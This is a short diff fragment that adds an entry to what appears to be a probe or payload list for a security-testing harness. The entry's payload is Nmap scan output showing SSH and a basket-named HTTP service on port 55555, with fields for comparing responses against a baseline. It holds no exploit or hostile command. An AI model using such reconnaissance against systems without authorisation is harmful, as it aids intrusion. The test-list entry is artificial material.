+    "payload": "PORT      STATE SERVICE VERSION\n22/tcp    open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)\n| ssh-hostkey:\n|   3072 aa:88:67:d7:13:3d:08:3a:8a:ce:9d:c4:dd:f3:e1:ed (RSA)\n|   256 ec:2e:b1:05:87:2a:0c:7d:b1:49:87:64:95:dc:8a:21 (ECDSA)\n|_  256 b3:0c:47:fb:a2:f2:12:cc:ce:0b:58:82:0e:50:43:36 (ED25519)\n55555/tcp open  unknown\n| fingerprint-strings:\n|   FourOhFourRequest:\n|     HTTP/1.0 400 Bad Request\n|     Content-Type: text/plain; charset=utf-8\n|     X-Content-Type-Options: nosniff\n|     Date: Sat, 09 Nov 2024 14:27:59 GMT\n|     Content-Length: 75\n|     invalid basket name; the name does not match pattern: ^[wd-_\\.]{1,250}$\n|   GenericLines, Help, Kerberos, LDAPSearchReq, LPDString, RTSPRequest, SSLSessionReq, TLSSessionReq, TerminalServerCookie:\n|     HTTP/1.1 400 Bad Request\n|     Content-Type: text/plain; charset=utf-8\n|     Connection: close\n|     Request\n|   GetRequest:\n|     HTTP/1.0 302 Found\n|     Content-Type: text/html; charset=utf-8\n|     Location: /web\n|     Date: Sat, 09 Nov 2024 14:27:33 GMT\n|     Content-Length: 27\n|     href=\"/web\">Found</a>.\n|   HTTPOptions:\n|     HTTP/1.0 200 OK\n|     Allow: GET, OPTIONS\n|     Date: Sat, 09 Nov 2024 14:27:33 GMT\n|_    Content-Length: 0",
+    "encoding": "none",
+    "expected_signal": "response differs from baseline",
+    "verify": "compare baseline vs payload response and save exact bytes"
+  }
+]
